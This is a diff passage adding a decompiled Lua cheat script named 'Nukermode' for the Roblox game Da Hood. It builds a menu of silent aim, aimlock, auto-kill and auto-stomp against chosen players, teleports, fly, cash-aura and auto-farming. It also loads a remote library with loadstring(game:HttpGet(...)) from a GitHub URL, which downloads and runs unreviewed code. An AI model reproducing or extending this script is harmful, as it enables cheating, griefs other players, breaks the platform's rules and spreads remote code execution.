+    _TextButton8.Font = Enum.Font.GothamSemibold
+    _TextButton8.Text = 'View'
+    _TextButton8.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton8.TextSize = 14
+
+    _TextButton8.MouseButton1Click:Connect(function()
+        if _TextButton8.Text ~= 'View' then
+            _CurrentCamera.CameraSubject = _LocalPlayer.Character:FindFirstChildWhichIsA('Humanoid')
+            _TextButton8.Text = 'View'
+        else
+            _TextButton8.Text = 'Unview'
+            _CurrentCamera.CameraSubject = _Players[_TextBox.Text].Character:FindFirstChildWhichIsA('Humanoid')
+        end
+    end)
+
+    _TextButton9.Name = 'Target'
+    _TextButton9.Parent = _Frame
+    _TextButton9.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton9.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton9.Position = _new2(0.35864979, 0, 0.387499988, 0)
+    _TextButton9.Size = _new2(0, 118, 0, 36)
+    _TextButton9.Font = Enum.Font.GothamSemibold
+    _TextButton9.Text = 'Target'
+    _TextButton9.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton9.TextSize = 14
+
+    _TextButton9.MouseButton1Down:connect(function()
+        if _TextButton9.Text ~= 'Target' then
+            _TextButton9.Text = 'Target'
+        else
+            _TextButton9.Text = 'Untarget'
+
+            pcall(function()
+                _Destroy(_LocalPlayer.Character.LeftHand.LeftWrist)
+                _Destroy(_LocalPlayer.Character.RightHand.RightWrist)
+            end)
+
+            local function u643()
+                if _FindFirstChild(_Players, _TextBox.Text).Character then
+                    _LocalPlayer.Character.LeftHand.CFrame = _new3(_Players[_TextBox.Text].Character.UpperTorso.Position)
+                    _LocalPlayer.Character.RightHand.CFrame = _new3(_Players[_TextBox.Text].Character.UpperTorso.Position)
+
+                    if _FindFirstChild(_Players, _TextBox.Text).Character.BodyEffects['K.O'].Value == true then
+                        _TextButton9.Text = 'Target'
+                    end
+                else
+                    _TextButton9.Text = 'Target'
+                end
+            end
+
+            local u644 = nil
+
+            local function v645()
+                u644:Disconnect()
+
+                _LocalPlayer.Character.LeftHand.CFrame = _LocalPlayer.Character.LeftLowerArm.CFrame
+                _LocalPlayer.Character.RightHand.CFrame = _LocalPlayer.Character.RightLowerArm.CFrame
+            end
+
+            (function()
+                u644 = _Heartbeat:Connect(u643)
+            end)()
+
+            repeat
+                wait()
+            until _TextButton9.Text == 'Target'
+
+            v645()
+        end
+    end)
+
+    _TextButton10.Name = 'AntiStomp'
+    _TextButton10.Parent = _Frame
+    _TextButton10.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton10.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton10.Position = _new2(0.35864979, 0, 0.537500024, 0)
+    _TextButton10.Size = _new2(0, 118, 0, 36)
+    _TextButton10.Font = Enum.Font.GothamSemibold
+    _TextButton10.Text = 'soon'
+    _TextButton10.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton10.TextSize = 14
+    _TextButton11.Name = 'Soon'
+    _TextButton11.Parent = _Frame
+    _TextButton11.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton11.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton11.Position = _new2(0.35864979, 0, 0.703125, 0)
+    _TextButton11.Size = _new2(0, 118, 0, 36)
+    _TextButton11.Font = Enum.Font.GothamSemibold
+    _TextButton11.Text = 'Soon'
+    _TextButton11.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton11.TextSize = 14
+    _TextButton12.Name = 'Close'
+    _TextButton12.Parent = _Frame
+    _TextButton12.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton12.BackgroundTransparency = 1
+    _TextButton12.Position = _new2(0.91772151, 0, -0.0711111128, 0)
+    _TextButton12.Size = _new2(0, 56, 0, 50)
+    _TextButton12.Font = Enum.Font.SourceSans
+    _TextButton12.Text = 'X'
+    _TextButton12.TextColor3 = Color3.fromRGB(255, 6, 6)
+    _TextButton12.TextSize = 30
+
+    _TextButton12.MouseButton1Down:connect(function()
+        _Destroy(_FindFirstChild(_CoreGui, 'ScreenGui'))
+    end)
+
+    _TextBox.Parent = _Frame
+    _TextBox.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    _TextBox.Position = _new2(0.761603355, 0, 0.693333328, 0)
+    _TextBox.Size = _new2(0, 100, 0, 31)
+    _TextBox.Font = Enum.Font.SourceSans
+    _TextBox.Text = 'Players name'
+    _TextBox.TextColor3 = Color3.fromRGB(0, 0, 0)
+    _TextBox.TextSize = 14
+
+    function SetPlayerInfo()
+        local v646 = _FindFirstChild(_Players, _TextBox.Text)
+
+        if v646 then
+            local v647, _ = _Players:GetUserThumbnailAsync(v646.UserId, Enum.ThumbnailType.HeadShot, Enum.ThumbnailSize.Size420x420)
+
+            _ImageLabel.Image = v647
+        end
+    end
+    function ShrinkName()
+        _TextBox.FocusLost:connect(function()
+            local v648 = next
+            local v649, v650 = _GetChildren(_Players)
+
+            while true do
+                local v651
+
+                v650, v651 = v648(v649, v650)
+
+                if v650 == nil then
+                    break
+                end
+                if _sub(_lower(v651.DisplayName), 1, string.len(_TextBox.Text)) == _lower(_TextBox.Text) or _sub(_lower(v651.Name), 1, string.len(_TextBox.Text)) == _lower(_TextBox.Text) then
+                    _TextBox.Text = v651.Name
+
+                    SetPlayerInfo()
+                end
+            end
+        end)
+    end
+
+    ShrinkName()
+end
+local function v654(p653)
+    u233.GiveAmmo = p653
+
+    _Heartbeat:connect(function()
+        if u233.GiveAmmo and (_Players[u233.Target].Character:FindFirstChildWhichIsA('Tool') and _Players[u233.Target].Character:FindFirstChildWhichIsA('Tool').Ammo.Value <= 5) then
+            _FireServer(_MainEvent, 'Reload', _Players[u233.Target].Character:FindFirstChildWhichIsA('Tool'))
+        end
+    end)
+end
+local function v657()
+    getgenv().Antilock = false
+
+    local _ScreenGui5 = _new('ScreenGui')
+    local _TextButton13 = _new('TextButton')
+
+    _ScreenGui5.Parent = _CoreGui
+    _ScreenGui5.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    _TextButton13.Name = 'Fling'
+    _TextButton13.Parent = _ScreenGui5
+    _TextButton13.Draggable = true
+    _TextButton13.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton13.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton13.Position = _new2(0.209, 520, 0.0040624964, 0)
+    _TextButton13.Size = _new2(0, 118, 0, 36)
+    _TextButton13.Font = Enum.Font.GothamSemibold
+    _TextButton13.Text = 'Anti lock N/A'
+    _TextButton13.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton13.TextSize = 14
+
+    _TextButton13.MouseButton1Down:connect(function()
+        if getgenv().Antilock ~= true then
+            if getgenv().Antilock == false then
+                getgenv().Antilock = true
+                _TextButton13.Text = 'Anti lock Enabled'
+            end
+        else
+            getgenv().Antilock = false
+            _TextButton13.Text = 'Anti lock Disabled'
+        end
+    end)
+    _Heartbeat:Connect(function()
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and (not _LocalPlayer.Character.BodyEffects['K.O'].Value and getgenv().Antilock))) then
+            _LocalPlayer.Character.HumanoidRootPart.CFrame = _LocalPlayer.Character.HumanoidRootPart.CFrame + _LocalPlayer.Character.Humanoid.MoveDirection * 0.260319
+        end
+    end)
+end
+local function v659(p658)
+    u233.AutoMediumArmor = p658
+
+    while u233.AutoMediumArmor do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and (not _LocalPlayer.Character.BodyEffects['K.O'].Value and _LocalPlayer.Character.BodyEffects.Armor.Value < 100))) then
+            u288('Medium Armor', '1648')
+        end
+
+        _Heartbeat:Wait()
+    end
+end
+local function v666()
+    local _ScreenGui6 = _new('ScreenGui')
+    local _TextButton14 = _new('TextButton')
+    local _TextButton15 = _new('TextButton')
+
+    _ScreenGui6.Parent = _CoreGui
+    _ScreenGui6.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    _TextButton14.Name = 'Fps'
+    _TextButton14.Parent = _ScreenGui6
+    _TextButton14.Draggable = true
+    _TextButton14.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton14.BackgroundTransparency = 1
+    _TextButton14.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton14.Position = _new2(0.8, 0, 0, 0)
+    _TextButton14.Size = _new2(0, 60, 0, 36)
+    _TextButton14.Font = Enum.Font.GothamSemibold
+    _TextButton14.Text = 'Fps: nil'
+    _TextButton14.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton14.TextSize = 13
+    _TextButton15.Name = 'Ping'
+    _TextButton15.Parent = _ScreenGui6
+    _TextButton15.Draggable = true
+    _TextButton15.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton15.BackgroundTransparency = 1
+    _TextButton15.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton15.Position = _new2(0.7, 0, 0, 0)
+    _TextButton15.Size = _new2(0, 60, 0, 36)
+    _TextButton15.Font = Enum.Font.GothamSemibold
+    _TextButton15.Text = 'Ping: nil'
+    _TextButton15.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton15.TextSize = 13
+
+    local u663 = 0
+
+    _RunService.RenderStepped:Connect(function(p664)
+        local v665 = _round(_DataPing:GetValue() * 100 / 100)
+
+        u663 = _floor(1 / p664)
+        _TextButton15.Text = 'Ping: ' .. v665
+        _TextButton14.Text = 'Fps: ' .. u663
+    end)
+end
+local function v669(p667)
+    u233.Kill = p667
+
+    local v668 = nil
+
+    while u233.Kill do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) then
+            v668 = v668 or _LocalPlayer.Character.HumanoidRootPart.CFrame
+
+            if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) and (_LocalPlayer.Character:FindFirstChildWhichIsA('Tool') and _WaitForChild(_LocalPlayer.Character:FindFirstChildWhichIsA('Tool'), 'Ammo').Value == 0) then
+                _FireServer(_MainEvent, 'Reload', _LocalPlayer.Character:FindFirstChildWhichIsA('Tool'))
+            end
+
+            AutoPrediction(u233.Kill)
+            u347(u233.Kill)
+            u576(u233.Kill)
+            u504(_Players[u233.Target], 5, 'Kill')
+            u509(_Players[u233.Target], 5, 'Kill')
+        end
+
+        _Heartbeat:Wait()
+    end
+
+    task.wait(0.2)
+
+    _LocalPlayer.Character.HumanoidRootPart.CFrame = v668
+
+    AutoPrediction(u233.Kill)
+    u347(u233.Kill)
+    u576(u233.Kill)
+end
+local function v676()
+    local _ScreenGui7 = _new('ScreenGui')
+    local _TextButton16 = _new('TextButton')
+
+    _ScreenGui7.Parent = _CoreGui
+    _ScreenGui7.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    _TextButton16.Name = 'Force reset'
+    _TextButton16.Parent = _ScreenGui7
+    _TextButton16.Draggable = true
+    _TextButton16.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton16.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton16.Position = _new2(2.00000002e-7, 571, 0.00406249659, -6, 0)
+    _TextButton16.Size = _new2(0, 60, 0, 36)
+    _TextButton16.Font = Enum.Font.GothamSemibold
+    _TextButton16.Text = 'Force-reset'
+    _TextButton16.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton16.TextSize = 13
+
+    _TextButton16.MouseButton1Click:connect(function()
+        local v672 = next
+        local v673, v674 = _GetChildren(_LocalPlayer.Character)
+
+        while true do
+            local v675
+
+            v674, v675 = v672(v673, v674)
+
+            if v674 == nil then
+                break
+            end
+            if _IsA(v675, 'BasePart') then
+                _Destroy(v675)
+            end
+        end
+    end)
+end
+local function v680(p677)
+    u233.SuperPunch = p677
+
+    local u678 = 'HumanoidRootPart'
+
+    _Heartbeat:Connect(function()
+        if u233.SuperPunch and (_FindFirstChild(_LocalPlayer.Character, 'Combat') and _LocalPlayer.Character.BodyEffects.Attacking.Value == true) then
+            local _Velocity2 = game.Players.LocalPlayer.Character[u678].Velocity
+
+            _LocalPlayer.Character[u678].AssemblyLinearVelocity = _new5(_random(300), _random(300), _random(300)) + _LocalPlayer.Character.HumanoidRootPart.CFrame.lookVector * 4
+
+            _RunService.RenderStepped:Wait()
+
+            _LocalPlayer.Character[u678].Velocity = _Velocity2
+        end
+    end)
+end
+local function v682(p681)
+    u233.Headless = p681
+
+    while u233.Headless do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) then
+            _LocalPlayer.Character.Head.Transparency = 2
+        end
+
+        _Heartbeat:Wait()
+    end
+
+    _LocalPlayer.Character.Head.Transparency = 0
+end
+local function v689()
+    _FireServer(_SayMessageRequest, 'Shazam!', 'All')
+
+    _Shirt = _LocalPlayer.Character:FindFirstChildOfClass('Shirt')
+    _Pants = _LocalPlayer.Character:FindFirstChildOfClass('Pants')
+    _Shirt.ShirtTemplate = 'rbxassetid://5127212935'
+    _Pants.PantsTemplate = 'rbxassetid://5128195686'
+
+    local _Animate3 = _LocalPlayer.Character.Animate
+    local _idle3 = _Animate3.idle
+    local _ = _Animate3.walk
+    local _run3 = _Animate3.run
+    local _ = _Animate3.jump
+    local _ = _Animate3.fall
+    local _Animation13 = _idle3.Animation1
+    local _Animation24 = _idle3.Animation2
+    local _RunAnim3 = _run3.RunAnim
+
+    _idle3.Parent = nil
+    _run3.Parent = nil
+
+    wait(2)
+
+    _Animation13.AnimationId = 'http://www.roblox.com/asset/?id=3541114300'
+    _Animation24.AnimationId = 'http://www.roblox.com/asset/?id=3541114300'
+    _RunAnim3.AnimationId = 'http://www.roblox.com/asset/?id=3541044388'
+
+    wait(2)
+
+    _idle3.Parent = _Animate3
+    _run3.Parent = _Animate3
+end
+
+loadstring(game:HttpGet('https://raw.githubusercontent.com/Allvideo/nukermode/main/LIBRARY'))()
+
+local _Nukermode = Window('Nukermode', 'Da Hood')
+local _Library = _CoreGui.Library
+
+if _FindFirstChild(_CoreGui, 'LibraryOpen') then
+    _CoreGui.LibraryOpen:Destroy()
+end
+
+local _ScreenGui8 = _new('ScreenGui')
+local _ImageButton = _new('ImageButton')
+local _UICorner = _new('UICorner')
+local _ImageLabel2 = _new('ImageLabel')
+
+_ScreenGui8.IgnoreGuiInset = true
+_ScreenGui8.Name = 'LibraryOpen'
+_ScreenGui8.Parent = _CoreGui
+_ImageButton.AnchorPoint = _new4(0.5, 0)
+_ImageButton.BackgroundTransparency = 1
+_ImageButton.Image = 'rbxassetid://9112973354'
+_ImageButton.Name = 'Open'
+_ImageButton.Parent = _ScreenGui8
+_ImageButton.Position = _new2(0.03, 0, 0, 100)
+_ImageButton.Size = _new2(0, 40, 0, 40)
+_ImageButton.ZIndex = 2
+_UICorner.CornerRadius = UDim.new(0, 6)
+_UICorner.Parent = _ImageButton
+_UICorner.Name = 'Rounding'
+_ImageLabel2.BackgroundTransparency = 1
+_ImageLabel2.Image = 'rbxassetid://9098469826'
+_ImageLabel2.ImageColor3 = Color3.fromRGB(24, 24, 24)
+_ImageLabel2.Parent = _ImageButton
+_ImageLabel2.Position = _new2(0, -12, 0, -12)
+_ImageLabel2.ScaleType = 'Slice'
+_ImageLabel2.Size = _new2(1, 24, 1, 24)
+_ImageLabel2.SliceCenter = Rect.new(20, 20, 492, 492)
+
+_ImageButton.MouseButton1Click:Connect(function()
+    if _Library.MainFrame.Visible ~= true then
+        if _Library.MainFrame.Visible == false then
+            _Library.MainFrame.Visible = true
+        end
+    else
+        _Library.MainFrame.Visible = false
+    end
+end)
+
+local _Main = _Nukermode:Tab('Main')
+local _AutoBuy = _Nukermode:Tab('Auto-Buy')
+local _FunStuff = _Nukermode:Tab('Fun-Stuff')
+local _Aimlock2 = _Nukermode:Tab('Aimlock')
+local _Animation4 = _Nukermode:Tab('Animation')
+local _AutoFarm = _Nukermode:Tab('Auto-Farm')
+local _Teleport = _Nukermode:Tab('Teleport')
+local _Target = _Nukermode:Tab('Target')
+local _Miscs = _Nukermode:Tab('Miscs')
+local _Credits = _Nukermode:Tab('Credits')
+local v706 = _Main:Label('')
+local v707 = _Main:Label('')
+local v708 = {
+    Bank = _new3(-450.8910827636719, 23.36570167541504, -282.6551208496094),
+    ['Kool-Club'] = _new3(-264.24319458008, 48.524436950684, -455.32354736328),
+    UFO = _new3(67.58708190917969, 139.0962677001953, -691.6583251953125),
+    Church = _new3(205.71926879882813, 23.876314163208008, -24.151119232177734),
+    Sewer = _new3(110.51118469238281, -26.653717041015625, -277.0257873535156),
+    ['GunShop AK'] = _new3(-585.1358642578125, 8.41109848022461, -747.0668334960938),
+    ['GunShop P90'] = _new3(492.3525085449219, 48.166812896728516, -626.8952026367188),
+    ['Gas-Station 1'] = _new3(591.2427978515625, 49.09635543823242, -263.10455322265625),
+    ['Gas-Station 2'] = _new3(-210.91421508789063, 21.851316452026367, -822.6622314453125),
+    ['Food-Uphill'] = _new3(299.9967956542969, 49.37897491455078, -613.5670776367188),
+    ['Food-Downhill'] = _new3(-335.137451171875, 23.778961181640625, -298.2235107421875),
+    Pit = _new3(162.87611389160156, -41.8537483215332, 154.51258850097656),
+    Graveyard = _new3(222.2645263671875, 21.846311569213867, 64.7125244140625),
+    FireStation = _new3(-139.29867553710938, 27.90802001953125, -96.85774993896484),
+    PoliceStation = _new3(-263.86041259765625, 21.896270751953125, -112.53016662597656),
+    VillanBase = _new3(-113.54537963867188, -58.60375213623047, 145.1428680419922),
+    FarAwayIsland = _new3(207.48085021972656, 38.346309661865234, 200014.953125),
+    ['Middle Admin Base'] = _new3(-799.5296630859375, -39.64921188354492, -887.7189331054688),
+    ['Admin Base'] = _new3(-877.1154174804688, -32.64920425415039, -533.341552734375),
+}
+
+v598(v707)
+v300(v706)
+_Main:Button('Right-Click', v304)
+_Main:Button('Macro', v309)
+_Main:Button('Target-Gui', v652)
+_Main:Button('Force-Reset', u320)
+_Main:Button('Force-Reset [Gui]', v676)
+_Main:Button('CFrame-Fly', v359)
+_Main:Button('Bring-Tool', v364)
+_Main:Toggle('Auto-Drop', false, v313)
+_Main:Dropdown('Money to autodrop', {
+    '1,000',
+    '2,000',
+    '3,000',
+    '4,000',
+    '5,000',
+    '6,000',
+    '7,000',
+    '8,000',
+    '9,000',
+    '10,000',
+}, function(p709)
+    u233.Money = u161(p709, ',', '')
+end)
+_Main:Toggle('Money-Esp', false, v344)
+_Main:Toggle('Cash-Aura', false, v319)
+_Main:Toggle('Anti-Stomp', false, u347)
+_Main:Toggle('Anti-Fling', false, v608)
+_Main:Toggle('Auto-Stomp', false, v322)
+_Main:Toggle('Auto-Block', false, v354)
+_Main:Toggle('Anti-Bag', false, v324)
+_Main:Toggle('Anti-Slow', false, v331)
+_Main:Toggle('Invisible-Bombox', false, v333)
+_Main:Toggle('Speed', false, v366)
+_Main:Toggle('Super-Jump', false, v368)
+_Main:Toggle('Auto-Reload', false, v370)
+_Main:Toggle('Auto-Mask', false, v372)
+_Main:Toggle('Invisible-Mask', false, v374)
+_Main:Toggle('See-Masked-Players', false, v384)
+
+local v710 = next
+local v711 = u576
+local u712 = u565
+local u713 = u288
+local v714 = nil
+local v715 = {
+    Stylish = {
+        Idle = 616136790,
+        Walk = 616146177,
+        Run = 616140816,
+        Jump = 616139451,
+        Fall = 616134815,
+    },
+    Robot = {
+        Idle = 616088211,
+        Walk = 616095330,
+        Run = 616091570,
+        Jump = 616090535,
+        Fall = 616087089,
+    },
+    Pirate = {
+        Idle = 750781874,
+        Walk = 750785693,
+        Run = 750783738,
+        Jump = 750782230,
+        Fall = 750780242,
+    },
+    Ninja = {
+        Idle = 656117400,
+        Walk = 656121766,
+        Run = 656118852,
+        Jump = 656117878,
+        Fall = 656115606,
+    },
+    Mage = {
+        Idle = 707742142,
+        Walk = 707897309,
+        Run = 707861613,
+        Jump = 707853694,
+        Fall = 707829716,
+    },
+    Levitation = {
+        Idle = 616006778,
+        Walk = 616013216,
+        Run = 616010382,
+        Jump = 616008936,
+        Fall = 616005863,
+    },
+    Knight = {
+        Idle = 657595757,
+        Walk = 657552124,
+        Run = 657564596,
+        Jump = 658409194,
+        Fall = 657600338,
+    },
+    Elder = {
+        Idle = 845397899,
+        Walk = 845403856,
+        Run = 845386501,
+        Jump = 845398858,
+        Fall = 845396048,
+    },
+    Cartoony = {
+        Idle = 742637544,
+        Walk = 742640026,
+        Run = 742638842,
+        Jump = 742637942,
+        Fall = 742637151,
+    },
+    Bubbly = {
+        Idle = 910004836,
+        Walk = 910034870,
+        Run = 910025107,
+        Jump = 910016857,
+        Fall = 910001910,
+    },
+    Astronaut = {
+        Idle = 891621366,
+        Walk = 891667138,
+        Run = 891636393,
+        Jump = 891627522,
+        Fall = 891617961,
+    },
+    Toy = {
+        Idle = 782841498,
+        Walk = 782843345,
+        Run = 782842708,
+        Jump = 782847020,
+        Fall = 782846423,
+    },
+    ['Super-Hero'] = {
+        Idle = 616111295,
+        Walk = 616122287,
+        Run = 616117076,
+        Jump = 616115533,
+        Fall = 616108001,
+    },
+    Vampire = {
+        Idle = 1083445855,
+        Walk = 1083473930,
+        Run = 1083462077,
+        Jump = 1083455352,
+        Fall = 1083443587,
+    },
+    Werewolf = {
+        Idle = 1083195517,
+        Walk = 1083178339,
+        Run = 1083216690,
+        Jump = 1083218792,
+        Fall = 1083189019,
+    },
+    Zombie = {
+        Idle = 616158929,
+        Walk = 616168032,
+        Run = 616163682,
+        Jump = 616161997,
+        Fall = 616157476,
+    },
+    Tryhard = {
+        Idle = 782841498,
+        Walk = 616168032,
+        Run = 616163682,
+        Jump = 1083218792,
+        Fall = 1083189019,
+    },
+}
+local v716 = {}
+
+while true do
+    local u717
+
+    v714, u717 = v710(v274, v714)
+
+    if v714 == nil then
+        break
+    end
+
+    _AutoBuy:Button(u717.Name .. ' - $' .. u158(u717.Price), function()
+        u713(u717.Name, u717.Price)
+    end)
+end
+
+_FunStuff:Button('Anti-Fog', v523)
+_FunStuff:Button('Low-GFX', v528)
+_FunStuff:Button('Invisible', v547)
+_FunStuff:Button('Glitch-Grab', v385)
+_FunStuff:Button('Chat-Logs', v391)
+_FunStuff:Button('Lasting-Bullet', v395)
+_FunStuff:Button('Skinny/Fat', v533)
+_FunStuff:Button('Speed-Tool', v402)
+_FunStuff:Button('Fake-macro tool', v537)
+_FunStuff:Button('Teleport-Tool', v539)
+_FunStuff:Button('Web-Swing', v545)
+_FunStuff:Button('broken-animation', v566)
+_FunStuff:Button('Zombie', v573)
+_FunStuff:Toggle('Spin', false, v498)
+_FunStuff:Toggle('Invisible-Gun', false, v394)
+_FunStuff:Toggle('Super-Punch', false, v680)
+_FunStuff:Toggle('Touch Me = Fling', false, v388)
+_FunStuff:Toggle('Fake-Lag', false, v390)
+_FunStuff:Toggle('Stop-Music', false, v401)
+_Aimlock2:Textbox('Prediction: Default(0)', false, function(p718)
+    u233.Prediction = p718
+end)
+_Aimlock2:Toggle('Auto-Prediction 1', false, v456)
+_Aimlock2:Toggle('Auto-Prediction 2', false, v458)
+_Aimlock2:Toggle('Auto-Prediction 3', false, v460)
+_Aimlock2:Toggle('Auto-Prediction 4', false, v462)
+_Aimlock2:Toggle('Aimlock-Tool', false, v426)
+_Aimlock2:Toggle('Cam-Lock', false, v433)
+_Aimlock2:Toggle('Silent-Aim', false, v454)
+
+local u719 = {
+    'Head',
+    'UpperTorso',
+    'LowerTorso',
+    'LeftUpperArm',
+    'LeftLowerArm',
+    'LeftHand',
+    'RightUpperArm',
+    'RightLowerArm',
+    'RightHand',
+    'LeftUpperLeg',
+    'LeftLowerLeg',
+    'LeftFoot',
+    'RightUpperLeg',
+    'RightLowerLeg',
+    'RightFoot',
+}
+local v720 = table.clone(u719)
+
+v720[#v720 + 1] = 'Random'
+
+local u721 = false
+
+_Aimlock2:Dropdown('AimPart', v720, function(p722)
+    if p722 == 'Random' then
+        if not u721 then
+            u721 = true
+
+            while u721 do
+                u233.AimPart = u719[_random(#u719)]
+
+                _Heartbeat:wait()
+            end
+        end
+    else
+        u721 = false
+        u233.AimPart = p722
+    end
+end)
+_Aimlock2:Toggle('Hide-Circle', false, v464)
+_Aimlock2:Textbox('Circle-Size: Default(150)', false, function(p723)
+    u233.Drawings.AimbotCircle.Radius = p723
+end)
+_Aimlock2:Toggle('Auto-Resolve', false, Resolve)
+_Aimlock2:Button('Anti-Lock', v657)
+
+local v724 = next
+local v725 = nil
+
+while true do
+    local u726
+
+    v725, u726 = v724(v715, v725)
+
+    if v725 == nil then
+        break
+    end
+
+    _Animation4:Button(v725, function()
+        u712(u726.Idle, u726.Walk, u726.Run, u726.Jump, u726.Fall)
+    end)
+end
+
+_AutoFarm:Toggle('Auto-Farm ATM', false, v489)
+_AutoFarm:Toggle('Auto-Box', false, v492)
+_AutoFarm:Toggle('Auto-Lettuce', false, v496)
+_AutoFarm:Toggle('Auto-Muscle', false, v494)
+_AutoFarm:Toggle('Knock All', false, v516)
+_AutoFarm:Toggle('Stomp Farm', false, v522)
+
+local v727 = next
+local v728 = nil
+
+while true do
+    local u729
+
+    v728, u729 = v727(v708, v728)
+
+    if v728 == nil then
+        break
+    end
+
+    _Teleport:Button(v728, function()
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) then
+            _LocalPlayer.Character.HumanoidRootPart.CFrame = u729
+        end
+    end)
+end
+
+local v730 = next
+local v731, v732 = _Players:GetPlayers()
+
+while true do
+    local v733
+
+    v732, v733 = v730(v731, v732)
+
+    if v732 == nil then
+        break
+    end
+
+    table.insert(v716, v733.DisplayName .. ' (@' .. v733.Name .. ')')
+end
+
+local _Players2 = _Target:Dropdown('Players', v716, function(p734)
+    u233.Target = p734:split('@')[2]:sub(1, -2)
+end)
+
+_Target:Button('Refresh Players', function()
+    _Players2:Clear()
+
+    local v736 = next
+    local v737, v738 = game:GetService('Players'):GetPlayers()
+    local v739 = {}
+
+    while true do
+        local v740
+
+        v738, v740 = v736(v737, v738)
+
+        if v738 == nil then
+            break
+        end
+
+        table.insert(v739, v740.DisplayName .. ' (@' .. v740.Name .. ')')
+    end
+
+    local v741 = next
+    local v742 = nil
+
+    while true do
+        local v743
+
+        v742, v743 = v741(v739, v742)
+
+        if v742 == nil then
+            break
+        end
+
+        _Players2:Add(v743)
+    end
+end)
+_Target:Textbox('Player:', false, function(p744)
+    u233.Target = p744
+end)
+_Target:Button('Goto', u574)
+_Target:Toggle('Goto', false, function(p745)
+    Goto = p745
+
+    while Goto do
+        u574()
+        _Heartbeat:Wait()
+    end
+end)
+_Target:Toggle('BringCrossBow', false, v611)
+_Target:Toggle('View', false, v711)
+_Target:Toggle('Auto-Stomp', false, v580)
+_Target:Toggle('Auto-Kill', false, v669)
+_Target:Toggle('Give-Ammo', false, v654)
+_Miscs:Toggle('Auto-Medium-Armor', false, v659)
+_Miscs:Toggle('Hide-Fluxus', false, v615)
+_Miscs:Toggle('Headless', false, v682)
+_Miscs:Button('Rejoin', function()
+    _TeleportService:Teleport(game.PlaceId, _LocalPlayer)
+end)
+_Miscs:Button('Ping/Fps counter', v666)
+_Miscs:Button('Shazam!', v689)
+_Miscs:Button('Animation-Pack', v212)
+_Credits:Label('Made by Allvideo#3489 and Sneaky!')
+_Credits:Button('Copy Discord Server', function()
+    setclipboard('https://discord.gg/eeHAHtKn5U')
+end)
